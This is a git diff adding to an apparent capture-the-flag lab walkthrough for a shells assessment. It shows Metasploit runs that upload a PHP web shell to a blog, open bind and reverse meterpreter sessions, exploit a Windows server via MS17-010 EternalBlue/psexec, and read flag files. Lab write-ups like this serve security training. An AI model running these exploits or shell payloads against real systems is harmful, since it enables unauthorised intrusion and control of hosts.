@@ -256,9 +256,135 @@ msf6 exploit(50064) > set USERNAME admin
 USERNAME => admin
 msf6 exploit(50064) > set PASSWORD admin123!@#
 PASSWORD => admin123!@#
-msf6 exploit(50064) > set VHOST blog.inlanefreight.htb
+msf6 exploit(50064) > set VHOST blog.inlanefreight.local
 VHOST => blog.inlanefreight.htb
 msf6 exploit(50064) > run
 ```
 
 - You can get all these credentials from hint
+
+```bash
+# Example output
+
+[*] Got CSRF token: 7997f48dff
+[*] Logging into the blog...
+[+] Successfully logged in with admin
+[*] Uploading shell...
+[+] Shell uploaded as data/i/4qiY.php
+[+] Payload successfully triggered !
+[*] Started bind TCP handler against 172.16.1.12:4444
+[*] Sending stage (39282 bytes) to 172.16.1.12
+[*] Meterpreter session 1 opened (0.0.0.0:0 -> 172.16.1.12:4444) at 2026-12-14 03:41:37 -0500
+
+meterpreter > 
+```
+
+- Now go to the directories. 
+
+```bash
+
+meterpreter > shell
+Process 1733 created.
+Channel 0 created.
+cd /customscripts/flag.txt
+/bin/sh: 1: cd: can't cd to /customscripts/flag.txt
+
+cd /customscripts
+ls
+flag.txt
+cat flag.txt
+B1nD_Shells_r_cool
+```
+
+---
+# Question 6
+- Now we move on to host 3. we nmap host 3 
+
+```bash
+nmap -sC -sV 172.16.1.13
+
+# Example output
+Nmap scan report for 172.16.1.13
+Host is up (0.035s latency).
+Not shown: 996 closed tcp ports (conn-refused)
+PORT    STATE SERVICE      VERSION
+80/tcp  open  http         Microsoft IIS httpd 10.0
+| http-methods: 
+|_  Potentially risky methods: TRACE
+|_http-server-header: Microsoft-IIS/10.0
+|_http-title: 172.16.1.13 - /
+135/tcp open  msrpc        Microsoft Windows RPC
+139/tcp open  netbios-ssn  Microsoft Windows netbios-ssn
+445/tcp open  microsoft-ds Windows Server 2016 Standard 14393 microsoft-ds
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-security-mode: 
+|   3.1.1: 
+|_    Message signing enabled but not required
+| smb2-time: 
+|   date: 2026-12-14T08:49:30
+|_  start_date: 2026-12-14T08:33:06
+|_clock-skew: mean: 2h40m00s, deviation: 4h37m07s, median: 0s
+|_nbstat: NetBIOS name: SHELLS-WINBLUE, NetBIOS user: <unknown>, NetBIOS MAC: a2:de:ad:bb:db:56 (unknown)
+| smb-security-mode: 
+|   account_used: <blank>
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: disabled (dangerous, but default)
+| smb-os-discovery: 
+|   OS: Windows Server 2016 Standard 14393 (Windows Server 2016 Standard 6.3)
+|   Computer name: SHELLS-WINBLUE
+|   NetBIOS computer name: SHELLS-WINBLUE\x00
+|   Workgroup: WORKGROUP\x00
+|_  System time: 2026-12-14T00:49:30-08:00
+
+```
+
+--- 
+# Question 7 
+- This one i look at the hint. Its says  ` It has been known to make many a sysadmin feel Blue.` Its obvious its Eternal Blue
+- Start metasploit again
+
+```bash
+msfconsole
+
+msf6 > search eternal blue
+
+Matching Modules
+================
+
+   #  Name                                      Disclosure Date  Rank     Check  Description
+   -  ----                                      ---------------  ----     -----  -----------
+   0  exploit/windows/smb/ms17_010_eternalblue  2017-03-14       average  Yes    MS17-010 EternalBlue SMB Remote Windows Kernel Pool Corruption
+   1  exploit/windows/smb/ms17_010_psexec       2017-03-14       normal   Yes    MS17-010 EternalRomance/EternalSynergy/EternalChampion SMB Remote Windows Code Execution                                                     
+   2  auxiliary/admin/smb/ms17_010_command      2017-03-14       normal   No     MS17-010 EternalRomance/EternalSynergy/EternalChampion SMB Remote Windows Command Execution                                                  
+   3  auxiliary/scanner/smb/smb_ms17_010                         normal   No     MS17-010 SMB RCE Detection
+   4  exploit/windows/smb/smb_doublepulsar_rce  2017-04-14       great    Yes    SMB DOUBLEPULSAR Remote Code Execution
+
+
+Interact with a module by name or index. For example info 4, use 4 or use exploit/windows/smb/smb_doublepulsar_rce                                                                                                            
+
+msf6 > use 1
+[*] No payload configured, defaulting to windows/meterpreter/reverse_tcp
+msf6 exploit(windows/smb/ms17_010_psexec) > 
+```
+- i use 1 
+
+```bash
+set rhosts 172.16.1.13
+set lhost 172.16.1.5
+run
+```
+
+```bash
+meterpreter > shell
+Process 1788 created.
+Channel 1 created.
+Microsoft Windows [Version 10.0.14393]
+(c) 2016 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>type C:\Users\Administrator\Desktop\Skills-flag.txt
+type C:\Users\Administrator\Desktop\Skills-flag.txt
+One-H0st-Down!
+```
